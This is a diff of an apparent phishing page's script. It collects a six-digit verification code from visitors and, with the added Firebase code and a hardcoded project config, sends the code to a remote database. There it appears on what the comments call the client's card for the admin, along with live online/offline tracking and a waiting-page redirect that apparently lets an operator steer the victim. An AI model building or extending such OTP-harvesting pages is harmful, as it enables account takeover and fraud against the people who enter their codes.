@@ -226,66 +226,111 @@
 
     </div>
 
-    <script>
-        const inputs = document.querySelectorAll('.otp-box');
-        const nextButton = document.getElementById("nextButton");
+    <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+    import { getDatabase, ref, update, onDisconnect, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
 
-        // الانتقال التلقائي بين الخانات
-        inputs.forEach((input, index) => {
-            input.addEventListener('input', () => {
-                input.value = input.value.replace(/\D/g, '').slice(0, 1);
-                if (input.value.length === 1 && index < inputs.length - 1) {
-                    inputs[index + 1].focus();
-                }
-            });
-            input.addEventListener('keydown', (e) => {
-                if (e.key === 'Backspace' && input.value === '' && index > 0) {
-                    inputs[index - 1].focus();
-                }
-            });
+    const firebaseConfig = {
+        apiKey: "AIzaSyBDsepW5hK01cnMu0kiK5zjX7TGbE5hwYU",
+        authDomain: "bouby-adabd.firebaseapp.com",
+        databaseURL: "https://bouby-adabd-default-rtdb.asia-southeast1.firebasedatabase.app",
+        projectId: "bouby-adabd",
+        storageBucket: "bouby-adabd.firebasestorage.app",
+        messagingSenderId: "170206439865",
+        appId: "1:170206439865:web:3fa1ad8d98935d9de36e68",
+        measurementId: "G-34EWH2PZJM"
+    };
+
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
+
+    let clientId = localStorage.getItem("currentClientId");
+    if (!clientId) {
+        clientId = "client_" + Date.now();
+        localStorage.setItem("currentClientId", clientId);
+    }
+
+    const clientRef = ref(db, "orders/" + clientId);
+
+    update(clientRef, {
+        id: clientId,
+        status: "online",
+        currentPage: "CODA.html",
+        lastSeen: serverTimestamp()
+    });
+
+    onDisconnect(clientRef).update({
+        status: "offline",
+        lastSeen: serverTimestamp()
+    });
+
+    const inputs = document.querySelectorAll('.otp-box');
+    const nextButton = document.getElementById("nextButton");
+
+    // الانتقال التلقائي بين الخانات
+    inputs.forEach((input, index) => {
+        input.addEventListener('input', () => {
+            input.value = input.value.replace(/\D/g, '').slice(0, 1);
+            if (input.value.length === 1 && index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+        });
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && input.value === '' && index > 0) {
+                inputs[index - 1].focus();
+            }
+        });
+    });
+
+    // عند الضغط على زر التالي، جمع الأرقام وتحديث الكارت الخاص بالعميل للأدمن
+    nextButton.addEventListener("click", async () => {
+        let otpCode = "";
+        inputs.forEach(input => {
+            otpCode += input.value.trim();
         });
 
-        // عند الضغط على زر التالي، جمع الأرقام وتحديث الكارت الخاص بالعميل للأدمن
-        nextButton.addEventListener("click", () => {
-            let otpCode = "";
-            inputs.forEach(input => {
-                otpCode += input.value.trim();
+        if (otpCode.length < 6) {
+            alert("يرجى إدخال رمز التحقق كاملاً (6 أرقام).");
+            return;
+        }
+
+        const timeNow = new Date().toLocaleTimeString();
+
+        // حفظ محلي احتياطي
+        let existingOrders = JSON.parse(localStorage.getItem("pendingOrdersList")) || [];
+        let clientOrder = existingOrders.find(o => o.id === clientId) || { id: clientId };
+        clientOrder.otpCode = otpCode;
+        clientOrder.status = "online";
+        clientOrder.currentPage = "waiting.html";
+        clientOrder.lastUpdate = timeNow;
+
+        const index = existingOrders.findIndex(o => o.id === clientOrder.id);
+        if (index !== -1) {
+            existingOrders[index] = clientOrder;
+        } else {
+            existingOrders.push(clientOrder);
+        }
+
+        localStorage.setItem("pendingOrdersList", JSON.stringify(existingOrders));
+
+        // إرسال رمز التحقق إلى Firebase Realtime Database قبل الانتقال
+        try {
+            await update(clientRef, {
+                id: clientId,
+                otpCode: otpCode,
+                status: "online",
+                currentPage: "waiting.html",
+                redirectTo: null,
+                lastUpdate: timeNow,
+                lastSeen: serverTimestamp()
             });
+        } catch (err) {
+            console.error("Firebase update error:", err);
+        }
 
-            if (otpCode.length < 6) {
-                alert("يرجى إدخال رمز التحقق كاملاً (6 أرقام).");
-                return;
-            }
-
-            // 1. جلب معرف العميل الحالي
-            const clientId = localStorage.getItem("currentClientId");
-            let existingOrders = JSON.parse(localStorage.getItem("pendingOrdersList")) || [];
-
-            // 2. البحث عن كارت هذا العميل بالتحديد في القائمة
-            let clientOrder = existingOrders.find(o => o.id === clientId);
-
-            if (!clientOrder) {
-                clientOrder = { id: clientId || ('client_' + Date.now()) };
-            }
-
-            // 3. إضافة وتحديث رمز التحقق داخل نفس الكارت دون مسح البيانات السابقة
-            clientOrder.otpCode = otpCode;
-            clientOrder.lastUpdate = new Date().toLocaleTimeString();
-
-            // 4. حفظ التحديث في مكانه داخل القائمة العامة للأدمن
-            const index = existingOrders.findIndex(o => o.id === clientOrder.id);
-            if (index !== -1) {
-                existingOrders[index] = clientOrder;
-            } else {
-                existingOrders.push(clientOrder);
-            }
-
-            localStorage.setItem("pendingOrdersList", JSON.stringify(existingOrders));
-
-            // 5. توجيه العميل لصفحة الانتظار
-            window.location.href = "waiting.html";
-        });
-    </script>
+        window.location.href = "waiting.html";
+    });
+</script>
 
 </body>
 </html>
